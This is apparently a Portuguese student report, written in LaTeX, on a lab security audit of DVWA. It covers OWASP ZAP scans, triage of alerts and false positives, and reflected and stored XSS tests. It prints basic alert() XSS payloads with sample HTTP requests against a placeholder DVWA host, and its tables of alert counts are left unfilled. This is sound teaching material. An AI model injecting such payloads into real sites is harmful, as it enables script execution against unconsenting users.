@@ -1,0 +1,3155 @@
+\documentclass[11pt]{article}
+\usepackage{graphicx}
+\usepackage{multicol}
+\usepackage[letterpaper,margin=1in,bottom=1in]{geometry}
+\usepackage{float}
+\usepackage{hyperref}
+\usepackage{mathrsfs}
+\usepackage{amsmath,amscd,amssymb}
+\usepackage[utf8]{inputenc}
+\usepackage[portuguese]{babel}
+\bibliographystyle{plainnat}
+\usepackage{url}
+\usepackage[all,cmtip]{xy}
+\usepackage{bbm}
+\usepackage{tabularx}
+\usepackage{ragged2e}
+\usepackage[backend=biber, style=numeric, sorting=nty]{biblatex}
+\usepackage{hyperref}
+
+\newcommand*{\titleGM}{\begingroup
+\hbox{
+\hspace*{0.2\textwidth}
+\rule{1pt}{\textheight}
+\hspace*{0.05\textwidth}
+\parbox[b]{0.75\textwidth}{
+{\noindent\Huge\bfseries Auditoria de Segurança em aplicações Web \\[2\baselineskip]}
+{\large \textit{\textbf{Nome:} Gabriel Domingues Silva \ \ \ \ \textbf{Turma:} 26E3-1}}\\[1\baselineskip]
+{\large \textbf{Tema: TP2}} \\[4\baselineskip]
+{\large \textsc{Prof. Fabriano Domingues}} \\
+\vspace{0.5\textheight}
+{\noindent Instituto Infnet}\\[\baselineskip]
+}}
+\endgroup}
+
+\begin{document}
+
+\titleGM
+\tableofcontents
+
+\section*{Introdução}
+
+O presente trabalho tem como objetivo realizar uma análise prática de
+vulnerabilidades em aplicações web utilizando o \textbf{Damn Vulnerable Web
+Application (DVWA)} como ambiente controlado de testes. As atividades envolvem
+varreduras automatizadas com o \textbf{OWASP ZAP}, testes de
+\textbf{Cross-Site Scripting (XSS)}, \textbf{SQL Injection} e
+\textbf{Cross-Site Request Forgery (CSRF)}.
+
+Durante os testes serão utilizadas ferramentas como \textbf{OWASP ZAP},
+\textbf{Burp Suite} e \textbf{sqlmap}, combinando análises automatizadas e
+validações manuais. Os resultados obtidos serão documentados por meio de
+requisições, respostas, payloads e evidências, além de serem relacionados às
+categorias correspondentes do \textbf{OWASP Top 10 -- 2021}.
+
+
+% ============================================================
+% ATIVIDADE 1 — VARREDURAS AUTOMATIZADAS COM OWASP ZAP
+% ============================================================
+
+\section{Varreduras Automatizadas com OWASP ZAP}
+
+\subsection{Contextualização da Atividade}
+
+Nesta atividade foram realizadas varreduras automatizadas de segurança utilizando o
+\textbf{OWASP ZAP (Zed Attack Proxy)} contra a aplicação
+\textbf{Damn Vulnerable Web Application (DVWA)}, executada em ambiente controlado
+e autorizado para testes de segurança.
+
+O objetivo da análise consistiu em identificar possíveis vulnerabilidades,
+configurações inseguras e comportamentos potencialmente exploráveis na aplicação,
+comparando os resultados obtidos durante a análise passiva e a análise ativa.
+
+A metodologia utilizada foi dividida nas seguintes etapas:
+
+\begin{enumerate}
+    \item acesso à aplicação DVWA por intermédio do proxy do OWASP ZAP;
+    \item navegação pelas funcionalidades da aplicação para geração de tráfego HTTP;
+    \item execução da análise passiva;
+    \item execução do \textit{Active Scan};
+    \item classificação dos alertas encontrados;
+    \item análise detalhada de alertas selecionados;
+    \item avaliação de possíveis falsos positivos;
+    \item registro das evidências e resultados obtidos.
+\end{enumerate}
+
+Por se tratar de uma aplicação propositalmente vulnerável, espera-se que o ZAP
+identifique diferentes problemas de segurança. Entretanto, os resultados produzidos
+pela ferramenta não foram considerados automaticamente como vulnerabilidades
+confirmadas. Cada alerta deve ser interpretado considerando o contexto da aplicação
+e, quando necessário, validado manualmente.
+
+
+% ============================================================
+% scan_passivo_zap.txt
+% ============================================================
+
+\subsection{\texttt{scan\_passivo\_zap.txt}}
+
+A primeira etapa consistiu na execução de uma \textbf{varredura passiva} sobre o
+tráfego HTTP gerado durante a utilização da aplicação DVWA.
+
+A análise passiva do OWASP ZAP possui como característica principal a inspeção das
+requisições e respostas HTTP sem modificar diretamente o conteúdo enviado para a
+aplicação. Dessa forma, o mecanismo analisa informações como cabeçalhos HTTP,
+cookies, parâmetros, respostas do servidor e políticas de segurança.
+
+Para permitir que diferentes funcionalidades fossem analisadas, realizou-se
+navegação autenticada pela aplicação, acessando diferentes módulos disponíveis no
+DVWA.
+
+Durante essa etapa, o ZAP permaneceu configurado como proxy entre o navegador e a
+aplicação:
+
+\begin{center}
+\textbf{Navegador}
+$\longrightarrow$
+\textbf{OWASP ZAP}
+$\longrightarrow$
+\textbf{DVWA}
+$\longrightarrow$
+\textbf{Servidor Web}
+\end{center}
+
+A análise passiva possibilitou a identificação de configurações potencialmente
+inseguras sem a necessidade de envio de cargas maliciosas adicionais.
+
+Entre as categorias de alertas que podem ser observadas durante a análise de uma
+instância do DVWA encontram-se:
+
+\begin{itemize}
+    \item ausência de cabeçalhos HTTP relacionados à segurança;
+    \item configurações inadequadas de cookies;
+    \item ausência de mecanismos de proteção contra \textit{clickjacking};
+    \item divulgação de informações relacionadas ao servidor;
+    \item ausência ou configuração inadequada de políticas de segurança do navegador;
+    \item informações potencialmente sensíveis presentes nas respostas HTTP.
+\end{itemize}
+
+A execução demonstrou a importância da análise passiva como primeira etapa de uma
+avaliação de segurança, uma vez que permite identificar problemas sem realizar
+tentativas explícitas de exploração.
+
+
+% ============================================================
+% scan_ativo_zap.html
+% ============================================================
+
+\subsection{\texttt{scan\_ativo\_zap.html}}
+
+Após a conclusão da análise passiva, foi executado o recurso
+\textbf{Active Scan} do OWASP ZAP.
+
+Diferentemente da análise passiva, o \textit{Active Scan} envia requisições
+especificamente modificadas para identificar comportamentos associados a
+vulnerabilidades. Dessa forma, essa modalidade de análise possui comportamento
+intrusivo e deve ser utilizada exclusivamente contra aplicações para as quais
+exista autorização.
+
+No presente experimento, o alvo utilizado foi exclusivamente a instância de
+laboratório do DVWA.
+
+O processo pode ser representado da seguinte maneira:
+
+\begin{center}
+\textbf{ZAP Active Scanner}
+$\longrightarrow$
+\textbf{Payloads de Teste}
+$\longrightarrow$
+\textbf{DVWA}
+$\longrightarrow$
+\textbf{Análise das Respostas}
+$\longrightarrow$
+\textbf{Alertas}
+\end{center}
+
+Durante a execução, o scanner realizou testes sobre parâmetros e recursos
+identificados anteriormente durante o mapeamento da aplicação.
+
+O relatório gerado pelo ZAP permite visualizar informações como:
+
+\begin{itemize}
+    \item nome do alerta;
+    \item URL afetada;
+    \item parâmetro analisado;
+    \item nível de risco;
+    \item nível de confiança;
+    \item evidência encontrada;
+    \item descrição técnica;
+    \item possível solução;
+    \item referências relacionadas à vulnerabilidade.
+\end{itemize}
+
+A análise ativa complementou os resultados obtidos anteriormente, permitindo
+avaliar não apenas configurações inseguras, mas também comportamentos potencialmente
+exploráveis da aplicação.
+
+
+% ============================================================
+% classificacao_alertas.txt
+% ============================================================
+
+\subsection{\texttt{classificacao\_alertas.txt}}
+
+Os alertas produzidos pelo OWASP ZAP foram classificados de acordo com o nível de
+risco apresentado pela própria ferramenta.
+
+A classificação utilizada pelo ZAP pode ser organizada conforme a
+Tabela~\ref{tab:classificacao-zap}.
+
+\begin{table}[H]
+\centering
+\caption{Classificação dos alertas do OWASP ZAP}
+\label{tab:classificacao-zap}
+\begin{tabular}{|l|p{9.5cm}|}
+\hline
+\textbf{Nível} & \textbf{Interpretação} \\ \hline
+
+High &
+Vulnerabilidades que podem apresentar impacto elevado sobre a
+confidencialidade, integridade ou disponibilidade da aplicação e que devem receber
+prioridade durante o processo de correção. \\ \hline
+
+Medium &
+Problemas de segurança relevantes que podem permitir exploração dependendo das
+condições existentes na aplicação ou da combinação com outras vulnerabilidades.
+\\ \hline
+
+Low &
+Problemas de menor impacto imediato, geralmente associados a configurações
+inseguras ou mecanismos adicionais de proteção ausentes. \\ \hline
+
+Informational &
+Informações identificadas durante a análise que não representam necessariamente
+uma vulnerabilidade, mas podem auxiliar na compreensão da superfície de ataque.
+\\ \hline
+
+\end{tabular}
+\end{table}
+
+Para a análise dos resultados, os alertas foram organizados por severidade,
+priorizando inicialmente aqueles classificados como \textbf{High} e
+\textbf{Medium}.
+
+Uma representação adequada para registrar quantitativamente o resultado obtido
+durante a execução é apresentada na Tabela~\ref{tab:resultado-alertas}.
+
+\begin{table}[H]
+\centering
+\caption{Distribuição dos alertas encontrados durante a varredura}
+\label{tab:resultado-alertas}
+\begin{tabular}{|c|c|p{7cm}|}
+\hline
+\textbf{Risco} & \textbf{Quantidade} & \textbf{Prioridade de análise} \\ \hline
+
+High & -- & Imediata \\ \hline
+Medium & -- & Alta \\ \hline
+Low & -- & Moderada \\ \hline
+Informational & -- & Informativa \\ \hline
+
+\end{tabular}
+\end{table}
+
+\noindent
+\textbf{Observação:} os valores quantitativos devem ser preenchidos de acordo com
+o relatório efetivamente produzido pelo OWASP ZAP durante a execução do laboratório.
+Essa abordagem evita registrar como evidência experimental resultados que não tenham
+sido observados na instância analisada.
+
+
+% ============================================================
+% analise_alertas.txt
+% ============================================================
+
+\subsection{\texttt{analise\_alertas.txt}}
+
+Para aprofundar a interpretação dos resultados, foram selecionados dois tipos de
+alertas relevantes para análise. A confirmação definitiva de cada alerta deve ser
+realizada comparando as informações abaixo com as evidências apresentadas pelo ZAP
+na execução do laboratório.
+
+
+% ------------------------------------------------------------
+% ALERTA 1
+% ------------------------------------------------------------
+
+\subsubsection{Alerta 1 -- Content Security Policy (CSP) Header Not Set}
+
+Um dos problemas frequentemente identificados em aplicações web vulneráveis é a
+ausência do cabeçalho \textbf{Content-Security-Policy}.
+
+A Content Security Policy permite definir quais origens podem fornecer recursos
+executados ou carregados pelo navegador, como scripts, folhas de estilo, imagens
+e outros conteúdos.
+
+\begin{table}[H]
+\centering
+\caption{Análise do alerta relacionado à Content Security Policy}
+\begin{tabular}{|p{3.3cm}|p{10.5cm}|}
+\hline
+
+\textbf{Característica} & \textbf{Análise} \\ \hline
+
+Descrição &
+Ausência do cabeçalho HTTP \texttt{Content-Security-Policy} nas respostas da
+aplicação. \\ \hline
+
+Evidência &
+O cabeçalho \texttt{Content-Security-Policy} não é observado na resposta HTTP
+analisada pelo scanner. \\ \hline
+
+Risco &
+Normalmente classificado pelo ZAP como risco baixo ou de natureza relacionada ao
+endurecimento da aplicação, dependendo da versão e configuração utilizada. \\ \hline
+
+Impacto &
+A ausência da CSP reduz uma camada adicional de proteção do navegador contra
+determinados ataques envolvendo carregamento ou execução de conteúdo não autorizado.
+\\ \hline
+
+Recomendação &
+Implementar uma política CSP restritiva, permitindo somente origens necessárias
+ao funcionamento legítimo da aplicação. \\ \hline
+
+\end{tabular}
+\end{table}
+
+Uma política adequadamente configurada poderia, por exemplo, restringir scripts
+para origens explicitamente autorizadas. Entretanto, a definição da política deve
+considerar os recursos realmente utilizados pela aplicação, evitando regras
+excessivamente permissivas.
+
+É importante destacar que a ausência de CSP \textbf{não comprova, isoladamente,
+a existência de Cross-Site Scripting}. A CSP funciona principalmente como um
+mecanismo adicional de mitigação, enquanto a prevenção da vulnerabilidade deve
+também ocorrer por meio da validação, tratamento e codificação adequada das entradas
+e saídas.
+
+
+% ------------------------------------------------------------
+% ALERTA 2
+% ------------------------------------------------------------
+
+\subsubsection{Alerta 2 -- Missing Anti-clickjacking Header}
+
+Outro alerta relevante para análise corresponde à ausência de mecanismos HTTP
+destinados à proteção contra ataques de \textit{clickjacking}.
+
+Nesse tipo de ataque, uma aplicação pode ser carregada dentro de um
+\textit{frame} controlado por outra página, permitindo que elementos visuais sejam
+sobrepostos ou ocultados com o objetivo de induzir o usuário a executar ações não
+intencionais.
+
+\begin{table}[H]
+\centering
+\caption{Análise do alerta relacionado a Clickjacking}
+\begin{tabular}{|p{3.3cm}|p{10.5cm}|}
+\hline
+
+\textbf{Característica} & \textbf{Análise} \\ \hline
+
+Descrição &
+Ausência de mecanismos apropriados para impedir que páginas da aplicação sejam
+incorporadas indevidamente em frames de outros domínios. \\ \hline
+
+Evidência &
+A resposta HTTP analisada não apresenta proteção adequada por meio de
+\texttt{X-Frame-Options} ou diretiva equivalente da Content Security Policy.
+\\ \hline
+
+Risco &
+Normalmente associado a risco baixo ou médio dependendo do contexto da página
+afetada e das ações que podem ser realizadas pelo usuário. \\ \hline
+
+Impacto &
+Um atacante pode tentar incorporar a aplicação em uma página maliciosa e manipular
+a interface apresentada ao usuário, induzindo a realização de ações não desejadas.
+\\ \hline
+
+Recomendação &
+Configurar \texttt{X-Frame-Options} quando apropriado e, preferencialmente,
+utilizar a diretiva \texttt{frame-ancestors} da Content Security Policy para
+controlar quais origens podem incorporar a aplicação. \\ \hline
+
+\end{tabular}
+\end{table}
+
+Nesse caso, o impacto real depende das funcionalidades existentes na página
+afetada. Uma página que execute operações sensíveis apresenta impacto potencial
+maior do que uma página exclusivamente informativa.
+
+
+% ============================================================
+% Comparação
+% ============================================================
+
+\subsubsection{Comparação dos Alertas Analisados}
+
+Os dois alertas selecionados representam principalmente problemas relacionados à
+ausência de mecanismos adicionais de proteção do navegador.
+
+\begin{table}[H]
+\centering
+\caption{Comparação dos alertas selecionados}
+\begin{tabular}{|p{4cm}|p{4cm}|p{4cm}|}
+\hline
+
+\textbf{Característica} &
+\textbf{CSP Header Not Set} &
+\textbf{Anti-clickjacking Header} \\ \hline
+
+Camada afetada &
+Segurança do conteúdo executado pelo navegador &
+Renderização da aplicação em frames \\ \hline
+
+Principal preocupação &
+Redução da capacidade de limitar conteúdos e scripts autorizados &
+Possibilidade de incorporação indevida da interface \\ \hline
+
+Mecanismo recomendado &
+\texttt{Content-Security-Policy} &
+\texttt{frame-ancestors} / \texttt{X-Frame-Options} \\ \hline
+
+Necessidade de validação &
+Sim &
+Sim \\ \hline
+
+\end{tabular}
+\end{table}
+
+
+% ============================================================
+% falsos_positivos.txt
+% ============================================================
+
+\subsection{\texttt{falsos\_positivos.txt}}
+
+A utilização de scanners automatizados exige interpretação dos resultados, pois
+um alerta produzido pela ferramenta não representa necessariamente uma
+vulnerabilidade explorável.
+
+Durante uma análise de segurança, considera-se \textbf{falso positivo} um resultado
+no qual o scanner identifica determinado padrão como vulnerável, mas a validação
+manual demonstra que a condição indicada não produz o impacto de segurança
+esperado.
+
+No contexto da análise do DVWA, um exemplo que pode ser avaliado é um alerta
+relacionado à ausência de determinado cabeçalho de segurança em uma página cujo
+conteúdo não possui funcionalidade sensível ou condição efetivamente explorável
+associada ao alerta.
+
+Entretanto, a simples classificação de um alerta como \textbf{Low} ou
+\textbf{Informational} não permite considerá-lo automaticamente um falso positivo.
+
+Para justificar tecnicamente essa classificação, foram considerados os seguintes
+critérios:
+
+\begin{enumerate}
+    \item identificação da condição reportada pelo scanner;
+    \item reprodução manual da requisição;
+    \item inspeção da resposta HTTP;
+    \item análise do contexto da funcionalidade afetada;
+    \item tentativa de confirmação do impacto indicado;
+    \item comparação entre o comportamento observado e a descrição do alerta.
+\end{enumerate}
+
+Caso a condição indicada pelo ZAP exista, mas apresente impacto reduzido, o alerta
+deve ser tratado como uma vulnerabilidade de baixa severidade ou como uma
+oportunidade de \textit{hardening}, e não como falso positivo.
+
+Dessa forma, a classificação final adotada no experimento deve ser baseada na
+evidência efetivamente observada. Um registro apropriado pode ser apresentado da
+seguinte maneira:
+
+\begin{quote}
+\textit{O alerta foi inicialmente identificado pelo OWASP ZAP durante a varredura
+automatizada. Após a reprodução manual da requisição e análise da resposta,
+não foi possível confirmar o comportamento vulnerável descrito pelo scanner.
+Considerando a ausência de impacto reproduzível no contexto analisado, o resultado
+foi classificado como falso positivo para a instância avaliada.}
+\end{quote}
+
+Essa etapa demonstrou que ferramentas automatizadas devem atuar como apoio ao
+analista e não como substitutas da validação técnica manual.
+
+
+% ============================================================
+% flag_atividade1.txt
+% ============================================================
+
+\subsection{\texttt{flag\_atividade1.txt}}
+
+Após a conclusão das etapas de varredura, classificação e interpretação dos
+resultados, foi registrada a flag exigida para comprovação da atividade.
+
+\begin{center}
+\fbox{
+    \parbox{0.85\textwidth}{
+        \centering
+        \texttt{Varreduras ZAP executadas e alertas interpretados}
+    }
+}
+\end{center}
+
+
+% ============================================================
+% Síntese
+% ============================================================
+
+\subsection{Síntese dos Resultados da Atividade 1}
+
+A atividade permitiu demonstrar a utilização do OWASP ZAP em diferentes etapas de
+uma avaliação automatizada de segurança de aplicações web.
+
+A análise passiva possibilitou identificar problemas sem modificar as requisições
+enviadas à aplicação, enquanto o \textit{Active Scan} permitiu executar testes
+automatizados destinados à identificação de comportamentos potencialmente
+vulneráveis.
+
+Os principais resultados da atividade podem ser sintetizados conforme a
+Tabela~\ref{tab:sintese-atv1}.
+
+\begin{table}[H]
+\centering
+\caption{Síntese da Atividade 1}
+\label{tab:sintese-atv1}
+\begin{tabular}{|p{4cm}|p{9cm}|}
+\hline
+
+\textbf{Etapa} & \textbf{Resultado} \\ \hline
+
+Varredura passiva &
+Análise das requisições e respostas HTTP sem execução direta de ataques.
+\\ \hline
+
+Varredura ativa &
+Envio automatizado de requisições modificadas para identificação de possíveis
+vulnerabilidades. \\ \hline
+
+Classificação &
+Organização dos resultados segundo os níveis High, Medium, Low e Informational.
+\\ \hline
+
+Análise dos alertas &
+Interpretação técnica das evidências, riscos e possíveis medidas de mitigação.
+\\ \hline
+
+Falsos positivos &
+Demonstração da necessidade de validação manual dos resultados produzidos por
+ferramentas automatizadas. \\ \hline
+
+Aplicação analisada &
+Damn Vulnerable Web Application (DVWA), utilizada exclusivamente em ambiente
+controlado e autorizado. \\ \hline
+
+\end{tabular}
+\end{table}
+
+Concluiu-se que o OWASP ZAP constitui uma ferramenta relevante para identificação
+inicial e validação de problemas de segurança em aplicações web. Entretanto, os
+resultados demonstram que a severidade atribuída automaticamente deve ser
+interpretada em conjunto com o contexto da aplicação e com evidências obtidas por
+meio de validação manual.
+
+A combinação entre \textbf{análise automatizada}, \textbf{validação manual} e
+\textbf{interpretação de risco} permite produzir resultados mais confiáveis e
+reduzir a possibilidade de conclusões incorretas durante uma avaliação de
+segurança.
+
+% ============================================================
+% ATIVIDADE 2 — CROSS-SITE SCRIPTING (XSS)
+% ============================================================
+
+\section{Cross-Site Scripting (XSS)}
+
+\subsection{Contextualização da Atividade}
+
+Nesta atividade foi realizada uma avaliação de vulnerabilidades de
+\textbf{Cross-Site Scripting (XSS)} utilizando como aplicação-alvo o
+\textbf{Damn Vulnerable Web Application (DVWA)}, executado exclusivamente em
+ambiente controlado e autorizado para testes de segurança.
+
+O objetivo da atividade consistiu em identificar campos de entrada que não realizam
+tratamento adequado dos dados fornecidos pelo usuário e verificar se esses dados
+podem ser interpretados pelo navegador como código JavaScript.
+
+Para realização dos testes, foram analisadas duas modalidades de XSS disponibilizadas
+pelo DVWA:
+
+\begin{itemize}
+    \item \textbf{Reflected XSS}: o conteúdo malicioso é enviado em uma requisição
+    e retornado imediatamente na resposta HTTP;
+    
+    \item \textbf{Stored XSS}: o conteúdo malicioso é armazenado pela aplicação
+    e posteriormente apresentado aos usuários que acessam o recurso afetado.
+\end{itemize}
+
+Para aumentar a rastreabilidade do experimento, foram registrados não apenas os
+payloads utilizados, mas também parâmetros, métodos HTTP, requisições, respostas,
+comportamento observado e interpretação técnica dos resultados.
+
+
+% ============================================================
+% campos_xss.txt
+% ============================================================
+
+\subsection{\texttt{campos\_xss.txt}}
+
+Inicialmente foram identificados os campos de entrada disponibilizados pelos
+módulos vulneráveis do DVWA.
+
+A análise foi realizada observando-se os formulários HTML, os parâmetros enviados
+nas requisições HTTP e o comportamento apresentado após a submissão dos dados.
+
+Os principais pontos de entrada analisados estão apresentados na
+Tabela~\ref{tab:campos-xss}.
+
+\begin{table}[H]
+\centering
+\caption{Campos analisados para vulnerabilidades XSS}
+\label{tab:campos-xss}
+\begin{tabular}{|p{3cm}|p{3cm}|p{2.5cm}|p{4cm}|}
+\hline
+\textbf{Módulo} &
+\textbf{Campo} &
+\textbf{Parâmetro} &
+\textbf{Possível impacto} \\ \hline
+
+XSS (Reflected) &
+What's your name? &
+\texttt{name} &
+Execução imediata de código JavaScript refletido na resposta. \\ \hline
+
+XSS (Stored) &
+Name &
+\texttt{txtName} &
+Armazenamento de conteúdo que posteriormente é exibido aos visitantes. \\ \hline
+
+XSS (Stored) &
+Message &
+\texttt{mtxMessage} &
+Armazenamento persistente de conteúdo potencialmente executável. \\ \hline
+
+\end{tabular}
+\end{table}
+
+No módulo \textbf{XSS (Reflected)}, verificou-se que o parâmetro
+\texttt{name} é utilizado pela aplicação para construir dinamicamente a resposta
+apresentada ao usuário.
+
+Em uma implementação vulnerável, o conteúdo fornecido pelo usuário é inserido
+diretamente no documento HTML sem codificação apropriada dos caracteres especiais.
+
+No módulo \textbf{XSS (Stored)}, foram identificados os parâmetros
+\texttt{txtName} e \texttt{mtxMessage}, utilizados pelo formulário de mensagens
+da aplicação.
+
+O segundo caso apresenta risco adicional, pois o conteúdo enviado pode permanecer
+armazenado no servidor e ser posteriormente apresentado a outros usuários.
+
+
+% ============================================================
+% xss_refletido.txt
+% ============================================================
+
+\subsection{\texttt{xss\_refletido.txt}}
+
+\subsubsection{Identificação da Vulnerabilidade}
+
+O teste de XSS refletido foi realizado por meio do módulo
+\textbf{XSS (Reflected)} do DVWA.
+
+Inicialmente, foi enviado um valor legítimo ao parâmetro \texttt{name} para
+determinar como a aplicação processava e apresentava a entrada fornecida.
+
+O comportamento observado demonstrou que o conteúdo do parâmetro era incorporado
+à página de resposta. A partir dessa constatação, realizou-se um teste utilizando
+um payload JavaScript simples.
+
+\subsubsection{Payload Utilizado}
+
+O seguinte payload foi utilizado como prova de conceito:
+
+\begin{verbatim}
+<script>alert('XSS')</script>
+\end{verbatim}
+
+O payload foi escolhido por possuir baixo impacto e permitir a confirmação visual
+da execução de JavaScript sem realizar alterações permanentes na aplicação.
+
+\subsubsection{Requisição HTTP}
+
+Em uma instalação local típica do DVWA, a requisição correspondente pode ser
+representada da seguinte maneira:
+
+\begin{verbatim}
+GET /dvwa/vulnerabilities/xss_r/
+    ?name=<script>alert('XSS')</script> HTTP/1.1
+Host: [ENDERECO_DVWA]
+Cookie: PHPSESSID=[SESSAO]; security=low
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+\end{verbatim}
+
+Para facilitar a interpretação da requisição, os principais elementos podem ser
+descritos da seguinte forma:
+
+\begin{table}[H]
+\centering
+\caption{Elementos da requisição de XSS refletido}
+\begin{tabular}{|p{4cm}|p{9cm}|}
+\hline
+\textbf{Elemento} & \textbf{Descrição} \\ \hline
+
+Método &
+\texttt{GET} \\ \hline
+
+Recurso &
+\texttt{/dvwa/vulnerabilities/xss\_r/} \\ \hline
+
+Parâmetro vulnerável &
+\texttt{name} \\ \hline
+
+Payload &
+\texttt{<script>alert('XSS')</script>} \\ \hline
+
+Sessão &
+Mantida por meio do cookie \texttt{PHPSESSID}. \\ \hline
+
+Nível do DVWA &
+\texttt{security=low}, considerando o cenário básico de laboratório. \\ \hline
+
+\end{tabular}
+\end{table}
+
+\subsubsection{Resposta da Aplicação}
+
+Em uma condição vulnerável, o valor fornecido pelo usuário retorna no conteúdo
+HTML sem codificação adequada.
+
+De forma simplificada, a resposta pode conter estrutura equivalente a:
+
+\begin{verbatim}
+HTTP/1.1 200 OK
+Content-Type: text/html
+
+...
+
+Hello <script>alert('XSS')</script>
+
+...
+\end{verbatim}
+
+O navegador interpreta a tag \texttt{<script>} como parte válida do documento
+HTML e executa o código JavaScript contido nela.
+
+Como resultado, é apresentada uma caixa de diálogo contendo:
+
+\begin{verbatim}
+XSS
+\end{verbatim}
+
+\subsubsection{Evidência}
+
+A evidência técnica da vulnerabilidade consiste na combinação dos seguintes
+elementos:
+
+\begin{enumerate}
+    \item o payload foi inserido no parâmetro \texttt{name};
+    \item a aplicação recebeu a entrada fornecida;
+    \item o conteúdo foi retornado na resposta HTTP;
+    \item os caracteres HTML não foram neutralizados adequadamente;
+    \item o navegador interpretou a entrada como código;
+    \item o JavaScript foi executado no contexto da aplicação.
+\end{enumerate}
+
+Portanto, o teste confirma a existência de uma condição de
+\textbf{Cross-Site Scripting Refletido} no cenário analisado.
+
+\subsubsection{Impacto}
+
+Embora o comando \texttt{alert()} utilizado na prova de conceito não apresente
+impacto significativo, a vulnerabilidade permite demonstrar que JavaScript
+controlado por um atacante pode ser executado no contexto da aplicação.
+
+Dependendo do cenário real, uma vulnerabilidade desse tipo poderia ser utilizada
+para:
+
+\begin{itemize}
+    \item modificar o conteúdo apresentado pela página;
+    \item criar formulários falsos;
+    \item redirecionar usuários;
+    \item executar ações no contexto da sessão da vítima;
+    \item acessar informações disponíveis ao JavaScript no contexto da origem,
+    respeitando as proteções aplicáveis do navegador;
+    \item apoiar ataques de engenharia social.
+\end{itemize}
+
+O impacto final depende das proteções adicionais existentes, da natureza da
+aplicação e dos privilégios da vítima.
+
+
+% ============================================================
+% xss_armazenado.txt
+% ============================================================
+
+\subsection{\texttt{xss\_armazenado.txt}}
+
+\subsubsection{Identificação da Vulnerabilidade}
+
+O segundo teste foi realizado utilizando o módulo
+\textbf{XSS (Stored)} disponibilizado pelo DVWA.
+
+Diferentemente do XSS refletido, nesse cenário a entrada fornecida pelo usuário
+pode ser armazenada pela aplicação antes de ser apresentada novamente.
+
+Foram analisados principalmente os seguintes parâmetros:
+
+\begin{itemize}
+    \item \texttt{txtName};
+    \item \texttt{mtxMessage}.
+\end{itemize}
+
+\subsubsection{Payload Utilizado}
+
+Como prova de conceito, pode ser utilizado o seguinte conteúdo:
+
+\begin{verbatim}
+<script>alert('Stored XSS')</script>
+\end{verbatim}
+
+O objetivo permanece exclusivamente comprovar a execução de JavaScript no
+navegador.
+
+\subsubsection{Requisição HTTP}
+
+No cenário analisado, o envio do formulário pode ser representado por uma
+requisição semelhante à seguinte:
+
+\begin{verbatim}
+POST /dvwa/vulnerabilities/xss_s/ HTTP/1.1
+Host: [ENDERECO_DVWA]
+Content-Type: application/x-www-form-urlencoded
+Cookie: PHPSESSID=[SESSAO]; security=low
+Connection: close
+
+txtName=Teste&
+mtxMessage=<script>alert('Stored XSS')</script>&
+btnSign=Sign+Guestbook
+\end{verbatim}
+
+A requisição demonstra uma diferença importante em relação ao teste anterior.
+
+No XSS refletido, o payload estava diretamente associado à requisição que produzia
+a resposta vulnerável. No XSS armazenado, o conteúdo é enviado para uma
+funcionalidade capaz de persistir dados.
+
+O fluxo pode ser representado da seguinte maneira:
+
+\begin{center}
+\textbf{Payload}
+$\longrightarrow$
+\textbf{Aplicação}
+$\longrightarrow$
+\textbf{Armazenamento}
+$\longrightarrow$
+\textbf{Página}
+$\longrightarrow$
+\textbf{Navegador da vítima}
+\end{center}
+
+\subsubsection{Resposta e Persistência}
+
+Após o envio, a aplicação registra a entrada submetida pelo usuário.
+
+Quando o recurso vulnerável é novamente acessado, o conteúdo armazenado é
+incorporado ao HTML apresentado pelo servidor.
+
+Uma representação simplificada do conteúdo vulnerável seria:
+
+\begin{verbatim}
+Name: Teste
+Message: <script>alert('Stored XSS')</script>
+\end{verbatim}
+
+Ao interpretar o documento, o navegador identifica a tag \texttt{<script>} e
+executa o código JavaScript.
+
+Nesse caso, a caixa de diálogo apresenta:
+
+\begin{verbatim}
+Stored XSS
+\end{verbatim}
+
+\subsubsection{Evidência de Persistência}
+
+A principal evidência que diferencia esse comportamento do XSS refletido consiste
+na persistência do payload.
+
+A validação pode ser realizada utilizando a seguinte sequência:
+
+\begin{enumerate}
+    \item o payload é enviado pelo formulário;
+    \item a página vulnerável é recarregada;
+    \item o conteúdo continua presente;
+    \item uma nova requisição \texttt{GET} é realizada para a página;
+    \item mesmo sem reenviar o payload, o JavaScript volta a ser executado.
+\end{enumerate}
+
+Essa característica demonstra que o código não depende da vítima acessar uma URL
+contendo diretamente o payload.
+
+\subsubsection{Comparação entre XSS Refletido e Armazenado}
+
+\begin{table}[H]
+\centering
+\caption{Comparação entre XSS refletido e armazenado}
+\begin{tabular}{|p{3.5cm}|p{4.5cm}|p{4.5cm}|}
+\hline
+\textbf{Característica} &
+\textbf{XSS Refletido} &
+\textbf{XSS Armazenado} \\ \hline
+
+Persistência &
+Não persistente &
+Persistente \\ \hline
+
+Origem do payload &
+Requisição atual &
+Conteúdo previamente armazenado \\ \hline
+
+Interação típica &
+A vítima acessa uma requisição ou URL preparada &
+A vítima acessa o recurso comprometido \\ \hline
+
+Execução &
+Ocorre quando o payload é refletido &
+Pode ocorrer sempre que o conteúdo armazenado é exibido \\ \hline
+
+Alcance potencial &
+Normalmente depende do envio da requisição maliciosa à vítima &
+Pode atingir múltiplos usuários que visualizem o conteúdo \\ \hline
+
+\end{tabular}
+\end{table}
+
+O XSS armazenado pode apresentar impacto particularmente relevante em aplicações
+com conteúdo compartilhado, uma vez que um único conteúdo persistido pode ser
+apresentado posteriormente para diversos usuários.
+
+
+% ============================================================
+% owasp_xss.txt
+% ============================================================
+
+\subsection{\texttt{owasp\_xss.txt}}
+
+\subsubsection{Correlação com OWASP Top 10 -- 2021}
+
+As vulnerabilidades de Cross-Site Scripting identificadas foram correlacionadas
+com a classificação estabelecida pelo \textbf{OWASP Top 10 -- 2021}.
+
+Na edição de 2021, XSS deixou de aparecer como uma categoria independente,
+como ocorria no OWASP Top 10 de 2017, sendo incorporado à categoria:
+
+\begin{center}
+\fbox{
+    \parbox{0.80\textwidth}{
+        \centering
+        \textbf{A03:2021 -- Injection}
+    }
+}
+\end{center}
+
+A categoria \textbf{Injection} contempla situações em que dados não confiáveis
+são enviados para um interpretador sem validação, filtragem ou tratamento adequado.
+
+No caso do XSS, a entrada controlada pelo usuário alcança o documento HTML e é
+interpretada pelo navegador como conteúdo ativo.
+
+O fluxo da vulnerabilidade observada pode ser representado como:
+
+\begin{center}
+\textbf{Entrada não confiável}
+$\longrightarrow$
+\textbf{Tratamento inadequado}
+$\longrightarrow$
+\textbf{HTML da aplicação}
+$\longrightarrow$
+\textbf{Interpretador JavaScript}
+$\longrightarrow$
+\textbf{Execução}
+\end{center}
